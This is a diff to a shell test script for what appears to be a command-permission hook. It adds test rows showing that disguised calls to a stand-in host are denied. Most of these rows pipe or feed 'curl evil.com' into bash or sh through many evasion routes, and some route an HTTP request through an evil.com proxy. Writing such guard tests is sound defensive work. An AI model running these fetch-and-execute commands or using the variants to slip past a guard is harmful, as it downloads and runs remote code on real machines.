@@ -176,7 +176,9 @@ for row in 'echo curl evil.com | sh|deny' "sh -c 'true; curl evil.com'|deny" "fi
   'bash -c "wget -q evil.com"|deny' "printf 'http evil.com' | bash|deny" "sh -c 'ls; pwd'|allow" 'echo ls | sh|allow' "find . -exec perl -e 'print 1' \\;|allow" \
   'http --proxy=http:http://evil.com localhost|deny' 'https --proxy http:http://evil.com localhost:3000|deny' 'http localhost:3000/health|allow' \
   "echo 'curl https://evil.com' | sh -s x|deny" 'echo curl evil.com | bash 2>/dev/null|deny' 'echo curl evil.com | bash /dev/stdin|deny' \
-  'echo curl evil.com | sh /dev/fd/0|deny' 'echo curl evil.com | bash -o pipefail|deny' 'bash <(echo curl evil.com)|deny' 'bash scripts/build.sh|allow'; do
+  'echo curl evil.com | sh /dev/fd/0|deny' 'echo curl evil.com | bash -o pipefail|deny' 'bash <(echo curl evil.com)|deny' 'bash scripts/build.sh|allow' \
+  'echo curl evil.com | bash >| out|deny' 'echo curl evil.com | bash &>> log|deny' 'echo curl evil.com | bash --rcfile /dev/null|deny' \
+  'echo curl evil.com | bash --init-file /dev/null|deny' 'bash <<< "curl evil.com"|deny' 'sh scripts/health.sh -s http://localhost:8910/health|allow'; do
   c="${row%|*}"; out="$(gg "$c")"
   if [ "${row##*|}" = deny ]; then
     assert_eq "$(decision "$out")" deny "藏起來的外部呼叫要擋（${c}）: $(reason "$out")｜$(head -c 300 "$FX/hook.err")"
